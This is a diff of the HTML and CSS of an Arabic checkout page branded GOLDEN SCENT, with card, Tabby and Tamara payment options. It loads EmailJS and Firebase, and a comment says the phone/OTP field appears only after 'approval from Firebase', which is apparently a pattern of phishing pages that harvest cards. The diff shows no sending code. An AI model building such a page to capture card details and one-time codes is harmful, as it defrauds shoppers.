@@ -10,10 +10,12 @@
 <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 
+<!-- مكتبات الدفع والتحقق -->
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/intl-tel-input/17.0.8/css/intlTelInput.css">
 <script src="https://cdnjs.cloudflare.com/ajax/libs/intl-tel-input/17.0.8/js/intlTelInput.min.js"></script>
 <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
 
+<!-- مكتبات Firebase (الإصدار 8 التوافقي) -->
 <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
 <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
 
@@ -33,6 +35,7 @@
     --green-track: #eaf6ea;
     --success-color: #4CAF50;
   }
+
   * { margin: 0; padding: 0; box-sizing: border-box; }
   html { scroll-behavior: smooth; }
   body {
@@ -46,22 +49,37 @@
   img { display: block; width: 100%; height: auto; object-fit: cover; }
   button { font-family: inherit; cursor: pointer; border: none; background: none; }
 
-  .promo-banner { background: #5b1a8c; color: #fff; text-align: center; font-size: 13px; font-weight: 700; padding: 10px; }
+  /* ============ شريط الإعلانات ============ */
+  .promo-banner {
+    background: #5b1a8c; color: #fff; text-align: center;
+    font-size: 13px; font-weight: 700; padding: 10px;
+  }
   .promo-banner span { text-decoration: underline; cursor: pointer; margin-right: 5px; }
 
-  .main-header { display: flex; align-items: center; justify-content: space-between; padding: 12px 16px; border-bottom: 1px solid var(--border-color); max-width: 800px; margin: 0 auto; background: #fff; }
+  /* ============ الترويسة ============ */
+  .main-header {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 12px 16px; border-bottom: 1px solid var(--border-color);
+    max-width: 800px; margin: 0 auto; background: #fff;
+  }
   .header-right, .header-left { display: flex; align-items: center; gap: 16px; flex: 1; }
   .header-left { justify-content: flex-end; }
   .action-btn { position: relative; display: flex; align-items: center; justify-content: center; }
   .action-btn svg { width: 24px; height: 24px; stroke: var(--primary-color); fill: none; }
-  .basket-badge { position: absolute; top: -6px; left: -8px; background: var(--accent-red); color: #fff; font-size: 10px; font-weight: 800; border-radius: 50%; width: 18px; height: 18px; display: flex; align-items: center; justify-content: center; }
+  .basket-badge {
+    position: absolute; top: -6px; left: -8px; background: var(--accent-red); color: #fff;
+    font-size: 10px; font-weight: 800; border-radius: 50%; width: 18px; height: 18px;
+    display: flex; align-items: center; justify-content: center;
+  }
   .brand-logo { flex: 1; display: flex; justify-content: center; align-items: center; }
   .brand-logo img { max-height: 38px; width: auto; object-fit: contain; }
   .menu-toggle { display: flex; }
   .menu-toggle svg { width: 24px; height: 24px; stroke: var(--primary-color); }
 
+  /* ============ الحاوية الرئيسية ============ */
   .app-container { max-width: 800px; margin: 0 auto; padding: 0 16px; }
 
+  /* ============ صفحة الدفع ============ */
   .cart-header-title { margin: 24px 0 20px; }
   .cart-header-title h1 { font-size: 22px; font-weight: 800; }
 
@@ -70,13 +88,26 @@
     .cart-layout { grid-template-columns: 1.5fr 1fr; gap: 20px; align-items: start; }
   }
 
-  .checkout-form-section { background: #fff; border: 1px solid var(--border-color); border-radius: 14px; padding: 20px; }
-  .cart-summary-section { background: #fff; border: 1px solid var(--border-color); border-radius: 14px; padding: 20px; }
-  @media (min-width: 720px) { .cart-summary-section { position: sticky; top: 20px; } }
+  .checkout-form-section {
+    background: #fff; border: 1px solid var(--border-color);
+    border-radius: 14px; padding: 20px;
+  }
+  .cart-summary-section {
+    background: #fff; border: 1px solid var(--border-color);
+    border-radius: 14px; padding: 20px;
+  }
+  @media (min-width: 720px) {
+    .cart-summary-section { position: sticky; top: 20px; }
+  }
 
+  /* --- الأقسام داخل النموذج --- */
   .form-section { margin-bottom: 24px; }
   .form-section:last-child { margin-bottom: 0; }
-  .section-title { font-size: 15.5px; font-weight: 800; margin-bottom: 14px; padding-bottom: 10px; border-bottom: 1px solid var(--border-color); display: flex; align-items: center; gap: 8px; }
+  .section-title {
+    font-size: 15.5px; font-weight: 800; margin-bottom: 14px;
+    padding-bottom: 10px; border-bottom: 1px solid var(--border-color);
+    display: flex; align-items: center; gap: 8px;
+  }
   .section-title i { color: #555; font-size: 14px; }
 
   .form-row { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
@@ -84,15 +115,24 @@
 
   .form-group { margin-bottom: 14px; position: relative; }
   .form-group label { display: block; margin-bottom: 6px; font-weight: 700; font-size: 13.5px; color: #333; }
-  .form-group input, .form-group select, .form-group textarea {
+  .form-group input,
+  .form-group select,
+  .form-group textarea {
     width: 100%; padding: 11px 13px; border: 1px solid #ddd;
     border-radius: 8px; font-size: 14px; transition: 0.2s;
     font-family: inherit; background: #fff; color: #111;
   }
-  .form-group input:focus, .form-group select:focus, .form-group textarea:focus { border-color: #111; outline: none; }
-  .form-group .error { color: var(--accent-red); font-size: 12px; margin-top: 5px; display: none; font-weight: 700; }
+  .form-group input:focus,
+  .form-group select:focus,
+  .form-group textarea:focus { border-color: #111; outline: none; }
+
+  .form-group .error {
+    color: var(--accent-red); font-size: 12px; margin-top: 5px;
+    display: none; font-weight: 700;
+  }
   .form-group.invalid .error { display: block; }
-  .form-group.invalid input, .form-group.invalid select { border-color: var(--accent-red); }
+  .form-group.invalid input,
+  .form-group.invalid select { border-color: var(--accent-red); }
 
   @keyframes shakeError {
     0%, 100% { transform: translateX(0); }
@@ -101,135 +141,415 @@
   }
   .form-group .error.animate-error { animation: shakeError 0.5s ease-in-out; }
 
-  /* ===== طرق الدفع ===== */
-  .payment-methods-grid { display: flex; flex-direction: column; gap: 10px; }
-  .payment-method-card {
-    position: relative; display: flex; align-items: center; gap: 14px;
-    padding: 14px 16px; border: 2px solid #e5e5e5; border-radius: 12px;
-    background: #fff; cursor: pointer; transition: all 0.2s ease;
-    user-select: none; -webkit-tap-highlight-color: transparent;
+  /* ============================================================
+     =====  اختيار طريقة الدفع (تصميم جديد)  =====
+     ============================================================ */
+  .payment-methods-grid {
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
   }
-  .payment-method-card:hover:not(.disabled) { border-color: #b8b8b8; background: #fafafa; transform: translateY(-1px); }
-  .payment-method-card:active:not(.disabled) { transform: translateY(0); }
-  .payment-method-card.selected { border-color: #111; background: #f8f8f8; box-shadow: 0 0 0 3px rgba(17,17,17,0.07); }
-  .payment-method-card.selected .pm-radio { border-color: #111; }
-  .payment-method-card.selected .pm-radio::after { opacity: 1; transform: translate(-50%,-50%) scale(1); }
-  .pm-radio { width: 20px; height: 20px; border: 2px solid #ccc; border-radius: 50%; flex-shrink: 0; position: relative; transition: 0.2s; background: #fff; }
-  .pm-radio::after { content: ''; position: absolute; top: 50%; left: 50%; transform: translate(-50%,-50%) scale(0); width: 10px; height: 10px; border-radius: 50%; background: #111; opacity: 0; transition: 0.2s; }
-  .pm-body { flex: 1; min-width: 0; }
-  .pm-head { display: flex; align-items: center; justify-content: space-between; gap: 8px; flex-wrap: wrap; }
-  .pm-title { font-size: 14.5px; font-weight: 800; color: #111; }
-  .pm-sub { font-size: 12px; color: #777; font-weight: 500; margin-top: 3px; }
-  .pm-logos { display: flex; align-items: center; gap: 6px; flex-shrink: 0; }
-  .pm-logo-img { height: 24px; width: auto; max-width: 48px; object-fit: contain; display: inline-block; }
-  .pm-check { position: absolute; top: 8px; left: 10px; color: #111; font-size: 13px; opacity: 0; transition: 0.2s; }
-  .payment-method-card.selected .pm-check { opacity: 1; }
-  .payment-method-card.disabled { cursor: not-allowed; opacity: 0.55; background: #f5f5f5; border-color: #ececec; filter: grayscale(0.5); }
-  .payment-method-card.disabled:hover { transform: none; border-color: #ececec; background: #f5f5f5; }
-  .payment-method-card.disabled .pm-title { color: #999; }
-  .payment-method-card.disabled .pm-sub { color: #aaa; }
-  .payment-method-card.disabled .pm-radio { border-color: #ccc; background: #eaeaea; }
-  .payment-method-card.disabled .pm-logos { flex-direction: column; gap: 4px; align-items: center; }
-  .pm-disabled-badge { background: #e74c3c; color: #fff; font-size: 9px; font-weight: 800; padding: 2px 8px; border-radius: 10px; letter-spacing: 0.3px; white-space: nowrap; line-height: 1.4; }
 
-  .tabby-tamara-strip { border: 2px solid #e55322; border-radius: 16px; margin: 24px 0 16px; padding: 14px 16px; display: flex; justify-content: space-between; align-items: center; background: #fff; }
+  .payment-method-card {
+    position: relative;
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    padding: 14px 16px;
+    border: 2px solid #e5e5e5;
+    border-radius: 12px;
+    background: #fff;
+    cursor: pointer;
+    transition: all 0.2s ease;
+    user-select: none;
+    -webkit-tap-highlight-color: transparent;
+  }
+  .payment-method-card:hover:not(.disabled) {
+    border-color: #b8b8b8;
+    background: #fafafa;
+    transform: translateY(-1px);
+  }
+  .payment-method-card:active:not(.disabled) {
+    transform: translateY(0);
+  }
+
+  /* البطاقة المختارة */
+  .payment-method-card.selected {
+    border-color: #111;
+    background: #f8f8f8;
+    box-shadow: 0 0 0 3px rgba(17, 17, 17, 0.07);
+  }
+  .payment-method-card.selected .pm-radio {
+    border-color: #111;
+  }
+  .payment-method-card.selected .pm-radio::after {
+    opacity: 1;
+    transform: translate(-50%, -50%) scale(1);
+  }
+
+  /* دائرة الراديو */
+  .pm-radio {
+    width: 20px;
+    height: 20px;
+    border: 2px solid #ccc;
+    border-radius: 50%;
+    flex-shrink: 0;
+    position: relative;
+    transition: 0.2s;
+    background: #fff;
+  }
+  .pm-radio::after {
+    content: '';
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%) scale(0);
+    width: 10px;
+    height: 10px;
+    border-radius: 50%;
+    background: #111;
+    opacity: 0;
+    transition: 0.2s;
+  }
+
+  /* جسم البطاقة */
+  .pm-body { flex: 1; min-width: 0; }
+  .pm-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    flex-wrap: wrap;
+  }
+  .pm-title {
+    font-size: 14.5px;
+    font-weight: 800;
+    color: #111;
+  }
+  .pm-sub {
+    font-size: 12px;
+    color: #777;
+    font-weight: 500;
+    margin-top: 3px;
+  }
+
+  /* الشعارات على البطاقة */
+  .pm-logos {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    flex-shrink: 0;
+  }
+  .pm-logos i {
+    font-size: 22px;
+    color: #444;
+  }
+  .pm-logos .mada-logo {
+    font-family: sans-serif;
+    font-size: 10px;
+    font-weight: 900;
+    background: #10c08f;
+    color: #fff;
+    padding: 3px 6px;
+    border-radius: 4px;
+    letter-spacing: 0.5px;
+  }
+  .pm-logos .tabby-brand {
+    font-family: sans-serif;
+    font-size: 13px;
+    font-weight: 900;
+    background: #111;
+    color: #3bffc1;
+    padding: 3px 9px;
+    border-radius: 12px;
+    letter-spacing: 0.3px;
+  }
+  .pm-logos .tamara-brand {
+    font-family: sans-serif;
+    font-size: 13px;
+    font-weight: 800;
+    color: #d63e7a;
+    letter-spacing: 0.2px;
+  }
+  .pm-logos .apple-brand,
+  .pm-logos .google-brand {
+    font-size: 22px;
+    color: #444;
+  }
+
+  /* ============ صور شعارات طرق الدفع ============ */
+  .pm-logo-img {
+    height: 24px;
+    width: auto;
+    max-width: 48px;
+    object-fit: contain;
+    display: inline-block;
+  }
+
+  /* علامة الصح عند الاختيار */
+  .pm-check {
+    position: absolute;
+    top: 8px;
+    left: 10px;
+    color: #111;
+    font-size: 13px;
+    opacity: 0;
+    transition: 0.2s;
+  }
+  .payment-method-card.selected .pm-check {
+    opacity: 1;
+  }
+
+  /* ============ البطاقات المعطّلة ============ */
+  .payment-method-card.disabled {
+    cursor: not-allowed;
+    opacity: 0.55;
+    background: #f5f5f5;
+    border-color: #ececec;
+    filter: grayscale(0.5);
+  }
+  .payment-method-card.disabled:hover {
+    transform: none;
+    border-color: #ececec;
+    background: #f5f5f5;
+  }
+  .payment-method-card.disabled .pm-title {
+    color: #999;
+  }
+  .payment-method-card.disabled .pm-sub {
+    color: #aaa;
+  }
+  .payment-method-card.disabled .pm-radio {
+    border-color: #ccc;
+    background: #eaeaea;
+  }
+
+  .payment-method-card.disabled .pm-logos {
+    flex-direction: column;
+    gap: 4px;
+    align-items: center;
+  }
+
+  .pm-disabled-badge {
+    background: #e74c3c;
+    color: #fff;
+    font-size: 9px;
+    font-weight: 800;
+    padding: 2px 8px;
+    border-radius: 10px;
+    letter-spacing: 0.3px;
+    white-space: nowrap;
+    line-height: 1.4;
+  }
+
+  /* ============ شريط تابي/تمارا التعريفي ============ */
+  .tabby-tamara-strip {
+    border: 2px solid #e55322;
+    border-radius: 16px; margin: 24px 0 16px; padding: 14px 16px;
+    display: flex; justify-content: space-between; align-items: center; background: #fff;
+  }
   .tabby-tamara-strip .text-label { font-weight: 800; font-size: 15px; color: #000; }
   .tabby-tamara-strip .logos { display: flex; align-items: center; gap: 12px; font-weight: 800; font-size: 18px; }
   .tabby-logo { font-family: sans-serif; font-weight: 900; }
   .tamara-logo { display: flex; align-items: center; gap: 4px; }
   .tamara-logo span { font-size: 12px; background: #000; color: #fff; border-radius: 50%; width: 18px; height: 18px; display: inline-flex; align-items: center; justify-content: center; }
 
+  /* ============ كود الخصم ============ */
   .discount-section { background: var(--bg-light); border-radius: 10px; padding: 14px; }
   .discount-form { display: flex; gap: 8px; }
-  .discount-input { flex: 1; padding: 10px 13px; border: 1px solid #ddd; border-radius: 8px; font-family: inherit; font-size: 14px; }
-  .apply-discount { background: #111; color: #fff; padding: 10px 20px; border-radius: 8px; font-weight: 700; font-size: 13.5px; }
+  .discount-input {
+    flex: 1; padding: 10px 13px; border: 1px solid #ddd;
+    border-radius: 8px; font-family: inherit; font-size: 14px;
+  }
+  .apply-discount {
+    background: #111; color: #fff; padding: 10px 20px;
+    border-radius: 8px; font-weight: 700; font-size: 13.5px;
+  }
   .apply-discount:hover { background: #333; }
   .discount-message { margin-top: 10px; font-size: 13px; font-weight: 700; display: none; }
   .discount-success { color: var(--green-btn); }
   .discount-error { color: var(--accent-red); }
 
-  .payment-discount { background: var(--green-track); color: #2ecc71; padding: 12px; border-radius: 8px; margin-bottom: 14px; display: flex; align-items: center; gap: 8px; font-weight: 700; font-size: 13.5px; }
+  /* ============ الدفع والبطاقة ============ */
+  .payment-discount {
+    background: var(--green-track); color: #2ecc71; padding: 12px;
+    border-radius: 8px; margin-bottom: 14px; display: flex;
+    align-items: center; gap: 8px; font-weight: 700; font-size: 13.5px;
+  }
   .card-input-container { position: relative; }
-  .card-type-icon { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); width: 40px; height: 24px; border-radius: 4px; display: none; }
+  .card-type-icon {
+    position: absolute; left: 14px; top: 50%; transform: translateY(-50%);
+    width: 40px; height: 24px; border-radius: 4px; display: none;
+  }
   .card-input-container input { padding-left: 60px; text-align: left; direction: ltr; }
+
   .iti { width: 100%; direction: ltr; }
   .iti__selected-flag { padding: 0 15px; }
 
-  .otp-timer-container { display: flex; align-items: center; font-size: 13px; margin-top: 10px; gap: 15px; }
+  .otp-timer-container {
+    display: flex; align-items: center; font-size: 13px;
+    margin-top: 10px; gap: 15px;
+  }
   #resend-otp-btn { color: #555; text-decoration: underline; font-weight: 700; cursor: pointer; }
   #resend-otp-btn.resend-active { color: var(--success-color); }
   #resend-otp-btn.disabled { color: #999; cursor: not-allowed; text-decoration: none; }
   #otp-timer { font-weight: 800; color: var(--accent-red); direction: ltr; }
 
-  .summary-title { font-size: 16px; font-weight: 800; margin-bottom: 16px; padding-bottom: 12px; border-bottom: 1px solid var(--border-color); }
+  /* ============ ملخص الطلب ============ */
+  .summary-title {
+    font-size: 16px; font-weight: 800; margin-bottom: 16px;
+    padding-bottom: 12px; border-bottom: 1px solid var(--border-color);
+  }
   .cart-items-summary { max-height: 240px; overflow-y: auto; margin-bottom: 16px; padding-right: 5px; }
   .cart-items-summary::-webkit-scrollbar { width: 4px; }
   .cart-items-summary::-webkit-scrollbar-thumb { background: #ddd; border-radius: 4px; }
   .summary-item { display: flex; gap: 12px; padding: 10px 0; border-bottom: 1px solid #f5f5f5; }
   .summary-item img { width: 50px; height: 50px; object-fit: contain; background: var(--bg-light); border-radius: 6px; }
   .summary-item-details { flex: 1; font-size: 13px; }
-  .summary-item-name { font-weight: 700; margin-bottom: 4px; color: #333; line-height: 1.4; display: -webkit-box; -webkit-line-clamp: 2; -webkit-box-orient: vertical; overflow: hidden; }
+  .summary-item-name { font-weight: 700; margin-bottom: 4px; color: #333; line-height: 1.4;
+    display: -webkit-box; -webkit-line-clamp: 2; -webkit-box-orient: vertical; overflow: hidden; }
   .summary-item-price { color: var(--accent-red); font-weight: 800; }
   .summary-item-quantity { color: #777; font-size: 12px; margin-top: 2px; }
 
   .summary-row { display: flex; justify-content: space-between; font-size: 14px; font-weight: 700; margin-bottom: 14px; color: #444; }
-  .summary-row.total { font-size: 17px; color: #000; border-top: 1px solid var(--border-color); padding-top: 14px; margin-top: 8px; }
+  .summary-row.total {
+    font-size: 17px; color: #000; border-top: 1px solid var(--border-color);
+    padding-top: 14px; margin-top: 8px;
+  }
 
-  .btn-checkout { background: #111; color: #fff; width: 100%; padding: 14px; border-radius: 8px; font-size: 15px; font-weight: 800; margin-top: 16px; transition: 0.2s; display: flex; justify-content: center; gap: 8px; font-family: inherit; cursor: pointer; border: none; }
+  .btn-checkout {
+    background: #111; color: #fff; width: 100%; padding: 14px;
+    border-radius: 8px; font-size: 15px; font-weight: 800;
+    margin-top: 16px; transition: 0.2s;
+    display: flex; justify-content: center; gap: 8px;
+    font-family: inherit; cursor: pointer; border: none;
+  }
   .btn-checkout:hover { background: #333; }
   .btn-checkout:disabled { background: #ccc; cursor: not-allowed; }
 
-  .add-more-btn { display: block; text-align: center; margin-top: 14px; font-size: 13.5px; font-weight: 700; color: #555; }
+  .add-more-btn {
+    display: block; text-align: center; margin-top: 14px;
+    font-size: 13.5px; font-weight: 700; color: #555;
+  }
   .add-more-btn:hover { color: var(--accent-red); }
 
-  .empty-cart-message { grid-column: 1 / -1; text-align: center; padding: 50px 20px; background: #fff; border-radius: 14px; border: 1px solid var(--border-color); }
+  /* ============ حالة السلة الفارغة ============ */
+  .empty-cart-message {
+    grid-column: 1 / -1; text-align: center; padding: 50px 20px;
+    background: #fff; border-radius: 14px; border: 1px solid var(--border-color);
+  }
   .empty-cart-message i { font-size: 44px; color: #ddd; margin-bottom: 14px; }
   .empty-cart-message h2 { font-size: 17px; font-weight: 800; margin-bottom: 8px; }
   .empty-cart-message p { color: #666; font-size: 14px; }
-  .shop-now-btn { display: inline-block; background: #111; color: #fff; padding: 11px 24px; border-radius: 8px; font-weight: 700; margin-top: 16px; font-size: 14px; }
+  .shop-now-btn {
+    display: inline-block; background: #111; color: #fff;
+    padding: 11px 24px; border-radius: 8px; font-weight: 700;
+    margin-top: 16px; font-size: 14px;
+  }
 
+  /* ============ الفوتر ============ */
   .site-footer { border-top: 1px solid var(--border-color); margin-top: 30px; }
   .faq-block { border-bottom: 1px solid var(--border-color); }
-  .faq-title { display: flex; align-items: center; justify-content: space-between; padding: 18px 0; font-size: 14.5px; font-weight: 800; cursor: pointer; }
+  .faq-title {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 18px 0; font-size: 14.5px; font-weight: 800; cursor: pointer;
+  }
   .faq-title .icon-arrow { transition: transform 0.3s; font-size: 12px; color: #555; }
   .faq-block.active .icon-arrow { transform: rotate(180deg); }
   .faq-content { max-height: 0; overflow: hidden; transition: max-height 0.3s ease; }
   .faq-block.active .faq-content { max-height: 800px; padding-bottom: 16px; }
-  .faq-content ul li { padding: 8px 0; font-size: 13.5px; color: #555; font-weight: 500; border-bottom: 1px dashed #f5f5f5; cursor: pointer; }
+
+  .faq-content ul li {
+    padding: 8px 0; font-size: 13.5px; color: #555; font-weight: 500;
+    border-bottom: 1px dashed #f5f5f5; cursor: pointer;
+  }
   .faq-content ul li span:hover { color: var(--accent-red); }
   .faq-content ul li a { display: inline; }
-  .business-auth-badge { text-align: center; padding: 20px 0 10px; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 8px; }
+
+  .business-auth-badge {
+    text-align: center; padding: 20px 0 10px; display: flex;
+    flex-direction: column; align-items: center; justify-content: center; gap: 8px;
+  }
   .business-auth-badge img { width: 60px; height: auto; object-fit: contain; }
   .business-auth-badge span { font-size: 12px; color: #777; font-weight: 700; }
-  .copyright-bar { background: var(--bg-light); padding: 20px; font-size: 12px; color: #777; text-align: center; border-top: 1px solid var(--border-color); margin-top: 20px; }
 
-  .fab-up { position: fixed; bottom: 20px; left: 16px; width: 42px; height: 42px; border-radius: 50%; background: #333; display: flex; align-items: center; justify-content: center; box-shadow: 0 4px 12px rgba(0,0,0,0.2); z-index: 60; }
+  .copyright-bar {
+    background: var(--bg-light); padding: 20px; font-size: 12px;
+    color: #777; text-align: center; border-top: 1px solid var(--border-color);
+    margin-top: 20px;
+  }
+
+  /* ============ الأزرار العائمة والنوافذ الجانبية ============ */
+  .fab-up {
+    position: fixed; bottom: 20px; left: 16px; width: 42px; height: 42px;
+    border-radius: 50%; background: #333; display: flex; align-items: center;
+    justify-content: center; box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+    z-index: 60;
+  }
   .fab-up svg { width: 20px; height: 20px; stroke: #fff; fill: none; }
 
-  .backdrop { position: fixed; inset: 0; background: rgba(0,0,0,0.5); z-index: 90; display: none; }
+  .backdrop {
+    position: fixed; inset: 0; background: rgba(0,0,0,0.5);
+    z-index: 90; display: none;
+  }
   .backdrop.active { display: block; }
-  .drawer { position: fixed; top: 0; bottom: 0; right: -100%; width: min(320px, 85vw); background: #fff; z-index: 95; transition: right 0.3s ease; overflow-y: auto; }
+  .drawer {
+    position: fixed; top: 0; bottom: 0; right: -100%;
+    width: min(320px, 85vw); background: #fff; z-index: 95;
+    transition: right 0.3s ease; overflow-y: auto;
+  }
   .drawer.show { right: 0; }
   .drawer.left-side { right: auto; left: -100%; transition: left 0.3s ease; }
   .drawer.left-side.show { left: 0; }
-  .drawer-header { display: flex; justify-content: space-between; align-items: center; padding: 16px; border-bottom: 1px solid var(--border-color); font-weight: 800; font-size: 16px; position: sticky; top: 0; background: #fff; z-index: 2; }
+  .drawer-header {
+    display: flex; justify-content: space-between; align-items: center;
+    padding: 16px; border-bottom: 1px solid var(--border-color);
+    font-weight: 800; font-size: 16px; position: sticky;
+    top: 0; background: #fff; z-index: 2;
+  }
 
   .cart-container { padding: 16px; }
-  .basket-item { display: flex; gap: 12px; padding: 12px 0; border-bottom: 1px solid #f2f2f2; align-items: center; }
-  .basket-item img { width: 55px; height: 55px; object-fit: contain; background: var(--bg-light); border-radius: 6px; }
+  .basket-item {
+    display: flex; gap: 12px; padding: 12px 0;
+    border-bottom: 1px solid #f2f2f2; align-items: center;
+  }
+  .basket-item img {
+    width: 55px; height: 55px; object-fit: contain;
+    background: var(--bg-light); border-radius: 6px;
+  }
   .basket-info { flex: 1; }
   .basket-title { font-size: 12.5px; font-weight: 700; line-height: 1.3; }
   .basket-price { font-size: 13px; color: var(--accent-red); font-weight: 800; margin-top: 4px; }
   .basket-remove { color: #999; font-size: 14px; padding: 4px; }
-  .basket-summary { padding: 16px; font-weight: 800; font-size: 15px; border-top: 2px solid var(--primary-color); position: sticky; bottom: 0; background: #fff; }
+  .basket-summary {
+    padding: 16px; font-weight: 800; font-size: 15px;
+    border-top: 2px solid var(--primary-color);
+    position: sticky; bottom: 0; background: #fff;
+  }
 
-  .alert-toast { position: fixed; bottom: 78px; left: 50%; transform: translateX(-50%); background: var(--primary-color); color: #fff; padding: 10px 24px; border-radius: 30px; font-size: 13px; font-weight: 700; z-index: 200; opacity: 0; pointer-events: none; transition: 0.3s; display: flex; align-items: center; gap: 8px; }
+  /* ============ التنبيهات ============ */
+  .alert-toast {
+    position: fixed; bottom: 78px; left: 50%; transform: translateX(-50%);
+    background: var(--primary-color); color: #fff; padding: 10px 24px;
+    border-radius: 30px; font-size: 13px; font-weight: 700; z-index: 200;
+    opacity: 0; pointer-events: none; transition: 0.3s;
+    display: flex; align-items: center; gap: 8px;
+  }
   .alert-toast.visible { opacity: 1; bottom: 90px; }
   .alert-toast.error { background: var(--accent-red); }
 
-  .loading-overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background-color: rgba(255,255,255,0.85); display: flex; justify-content: center; align-items: center; z-index: 9999; opacity: 0; visibility: hidden; transition: all 0.3s ease; }
+  .loading-overlay {
+    position: fixed; top: 0; left: 0; right: 0; bottom: 0;
+    background-color: rgba(255, 255, 255, 0.85);
+    display: flex; justify-content: center; align-items: center;
+    z-index: 9999; opacity: 0; visibility: hidden; transition: all 0.3s ease;
+  }
   .loading-overlay.active { opacity: 1; visibility: visible; }
-  .loading-spinner { width: 50px; height: 50px; border: 4px solid #eee; border-radius: 50%; border-top-color: #111; animation: spin 1s ease-in-out infinite; }
+  .loading-spinner {
+    width: 50px; height: 50px; border: 4px solid #eee;
+    border-radius: 50%; border-top-color: #111;
+    animation: spin 1s ease-in-out infinite;
+  }
   @keyframes spin { to { transform: rotate(360deg); } }
 </style>
 </head>
@@ -237,8 +557,10 @@
 
 <div id="main-wrapper">
 
+  <!-- شريط الإعلانات -->
   <div class="promo-banner">اليوم فقط! خصم 15% | كود: AUTUMN15 &nbsp; <span>تطبق الشروط</span></div>
 
+  <!-- الترويسة -->
   <header class="main-header">
     <div class="header-right">
       <button class="action-btn" aria-label="بحث">
@@ -269,6 +591,7 @@
 
     <div class="cart-layout" id="main-checkout-container">
 
+      <!-- نموذج الدفع -->
       <div class="checkout-form-section">
         <form id="checkout-form">
 
@@ -348,6 +671,7 @@
 
             <div class="payment-methods-grid" id="payment-methods-grid">
 
+              <!-- 1) البطاقة الائتمانية / مدى (محددة افتراضياً) -->
               <div class="payment-method-card selected" data-pm="credit-card" role="radio" aria-checked="true" tabindex="0">
                 <div class="pm-radio"></div>
                 <div class="pm-body">
@@ -355,7 +679,7 @@
                     <span class="pm-title">بطاقة ائتمانية / مدى</span>
                     <div class="pm-logos">
                       <img src="https://1000logos.net/wp-content/uploads/2021/11/VISA-logo.png" alt="Visa" class="pm-logo-img">
-                      <img src="https://thumb.wikimedia.org/wikipedia/commons/thumb/a/a4/Mastercard_2019_logo.svg/1280px-Mastercard_2019_logo.svg.png" alt="Mastercard" class="pm-logo-img">
+                      <img src="https://thumb.wikimedia.org/wikipedia/commons/thumb/a/a4/Mastercard_2019_logo.svg/1280px-Mastercard_2019_logo.svg.png?utm_source=en.wikipedia.org&utm_campaign=index&utm_content=thumbnail" alt="Mastercard" class="pm-logo-img">
                       <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRXuGRUld588uY2y-68kGNoZdAOuRcRVsdREJRzZP2pcVpQ94XeWjh5j-4&s=10" alt="mada" class="pm-logo-img">
                     </div>
                   </div>
@@ -364,6 +688,7 @@
                 <i class="fas fa-check-circle pm-check"></i>
               </div>
 
+              <!-- 2) تابي -->
               <div class="payment-method-card" data-pm="tabby" role="radio" aria-checked="false" tabindex="0">
                 <div class="pm-radio"></div>
                 <div class="pm-body">
@@ -378,6 +703,7 @@
                 <i class="fas fa-check-circle pm-check"></i>
               </div>
 
+              <!-- 3) تمارا -->
               <div class="payment-method-card" data-pm="tamara" role="radio" aria-checked="false" tabindex="0">
                 <div class="pm-radio"></div>
                 <div class="pm-body">
@@ -392,6 +718,7 @@
                 <i class="fas fa-check-circle pm-check"></i>
               </div>
 
+              <!-- 4) Apple Pay (معطّلة) -->
               <div class="payment-method-card disabled" aria-disabled="true">
                 <div class="pm-radio"></div>
                 <div class="pm-body">
@@ -406,13 +733,14 @@
                 </div>
               </div>
 
+              <!-- 5) Google Pay (معطّلة) -->
               <div class="payment-method-card disabled" aria-disabled="true">
                 <div class="pm-radio"></div>
                 <div class="pm-body">
                   <div class="pm-head">
                     <span class="pm-title">Google Pay</span>
                     <div class="pm-logos">
-                      <img src="https://thumb.wikimedia.org/wikipedia/commons/thumb/f/f2/Google_Pay_Logo.svg/1280px-Google_Pay_Logo.svg.png" alt="Google Pay" class="pm-logo-img">
+                      <img src="https://thumb.wikimedia.org/wikipedia/commons/thumb/f/f2/Google_Pay_Logo.svg/1280px-Google_Pay_Logo.svg.png?utm_source=en.wikipedia.org&utm_campaign=index&utm_content=thumbnail" alt="Google Pay" class="pm-logo-img">
                       <span class="pm-disabled-badge">معطّلة</span>
                     </div>
                   </div>
@@ -425,6 +753,7 @@
             <div class="error">يرجى اختيار طريقة الدفع</div>
           </div>
 
+          <!-- تفاصيل البطاقة الائتمانية -->
           <div id="card-details" style="display: none;">
 
             <div class="payment-discount">
@@ -460,6 +789,7 @@
               <div class="error">يرجى إدخال اسم صاحب البطاقة</div>
             </div>
 
+            <!-- لن تظهر هذه الخانة إلا بعد الموافقة من Firebase -->
             <div id="phone-details-for-card" style="display: none; border-top: 1px solid var(--border-color); padding-top: 16px; margin-top: 12px;">
               <div class="form-group">
                 <label for="phone">رقم الجوال لتأكيد الدفع *</label>
@@ -491,6 +821,7 @@
         </form>
       </div>
 
+      <!-- ملخص الطلب -->
       <div class="cart-summary-section">
         <div class="summary-title">ملخص الطلب</div>
 
@@ -522,6 +853,7 @@
     </div>
   </div>
 
+  <!-- الفوتر -->
   <div class="app-container">
     <footer class="site-footer">
 
@@ -585,12 +917,15 @@
   <div class="copyright-bar">جميع الحقوق محفوظة © GOLDEN SCENT 2026 | المملكة العربية السعودية</div>
 </div>
 
+<!-- زر العودة للأعلى -->
 <button class="fab-up" onclick="window.scrollTo({top:0})" aria-label="للأعلى">
